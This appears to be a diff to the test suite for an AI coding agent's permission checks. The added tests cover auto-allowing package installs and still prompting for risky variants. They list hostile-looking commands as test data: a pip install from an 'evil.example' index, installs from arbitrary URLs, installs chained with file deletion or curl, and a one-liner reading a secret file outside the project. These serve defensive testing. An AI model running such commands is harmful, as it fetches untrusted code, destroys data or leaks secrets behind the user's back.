@@ -17,7 +17,7 @@ afterAll(() => rmSync(root, { recursive: true, force: true }))
 
 /** ask: ask for everything. edits: change files freely. list: also run listed commands. all: also run any command. */
 type Mode = 'ask' | 'edits' | 'list' | 'all'
-const ask = (r: Partial<ToolRequest>, mode: Mode = 'edits', commands: string[] = []) => decide({ action: r.tool!, resources: [], input: {}, files: null, outside: false, tool: '', ...r }, folder, { edits: mode === 'ask' ? 'ask' : 'always', shell: mode === 'all' ? 'always' : 'ask', commands: mode === 'list' ? commands : [] })
+const ask = (r: Partial<ToolRequest>, mode: Mode = 'edits', commands: string[] = []) => decide({ action: r.tool!, resources: [], input: {}, files: null, outside: false, tool: '', ...r }, folder, { edits: mode === 'ask' ? 'ask' : 'always', shell: mode === 'all' ? 'always' : 'ask', packages: 'ask', commands: mode === 'list' ? commands : [] })
 const edit = (file: string, mode: Mode = 'edits', extra: { status?: string; patch?: string } = {}) => ask({ tool: 'edit', action: 'edit', input: { path: file }, resources: [file], files: [{ file, status: 'modified', patch: '+x', ...extra }] }, mode)
 const run = (command: string, mode: Mode = 'list', allowed = [command], input = {}) => ask({ tool: 'shell', input: { command, ...input } }, mode, allowed)
 
@@ -118,4 +118,22 @@ it('does not take code in a command for a drive or a folder', () => {
   const outside = (c: string) => reachesOutside(c, 'C:\\work\\app', 'C:\\work\\app')
   for (const c of ['python -c "\ndef c(d):\n for b in d:\n  x=b\nprint(1)"', "node -e \"const a = b ? c : d\"", 'python -c "for i in range(3): print(i)"']) expect(outside(c), c).toBe(false)
   for (const c of ['dir d:', 'cd "D:"', 'type "D:\\x y\\a.txt"', 'python -c "print(open(\'D:/secret.txt\').read())"', 'python -c "import os; os.listdir(\'../..\')"', 'copy a.txt e:', 'cd d: ; python -c "for b in d: pass"']) expect(outside(c), c).toBe(true)
+})
+
+describe('packages for the project', () => {
+  const rule = (command: string, packages: 'ask' | 'always' = 'always', shell: 'ask' | 'always' = 'ask', sandboxed = true) => decide({ action: 'shell', resources: [], tool: 'shell', input: { command }, files: null, outside: false }, folder, { edits: 'always', shell, packages, commands: [] }, sandboxed)
+  const FINE = ['npm install', 'npm i left-pad', 'npm ci', 'pip install pygame numpy --quiet', 'python -m pip install pygame', '.venv\\Scripts\\python.exe -m pip install -r requirements.txt', 'python -m venv .venv; .\\.venv\\Scripts\\pip install pygame numpy --quiet', 'pnpm add react', 'yarn', 'uv add rich', 'cargo add serde']
+  it('do not ask any more once they are allowed, also when other commands still do', () => {
+    for (const c of FINE) expect([c, rule(c).effect], c).toEqual([c, 'allow'])
+    // Before that, the question says that it is only about packages, so it can offer "Always allow".
+    for (const c of FINE) expect([c, rule(c, 'ask', 'always')], c).toEqual([c, { effect: 'ask', reasons: ['It may install software.'], packages: true }])
+  })
+  it('do not let anything else through', () => {
+    // Something else runs too, so the permission for commands decides.
+    const mixed = 'python -m venv .venv; .\\.venv\\Scripts\\pip install pygame; .\\.venv\\Scripts\\python -c "import pygame"'
+    expect([rule(mixed).effect, rule(mixed, 'always', 'always').effect]).toEqual(['ask', 'allow'])
+    for (const c of ['npm install -g serve', 'npm install --prefix C:/x a', 'pip install --user x', 'pip install --index-url https://evil.example/simple x', 'pip install git+https://github.com/a/b', 'pip install https://a.example/x.whl', 'npm install https://a.example/x.tgz', 'winget install Python', 'choco install git', 'msiexec /i a.msi', 'npx some-tool', 'npm install; Remove-Item src', 'npm install; git push', 'npm install; curl https://a.example', 'pip install x; winget install y', 'pip uninstall x', 'npm create vite'])
+      expect([c, rule(c, 'always', 'always').effect], c).toEqual([c, 'ask'])
+    expect(rule('npm install', 'always', 'always', false).effect, 'never outside the sandbox').toBe('ask')
+  })
 })
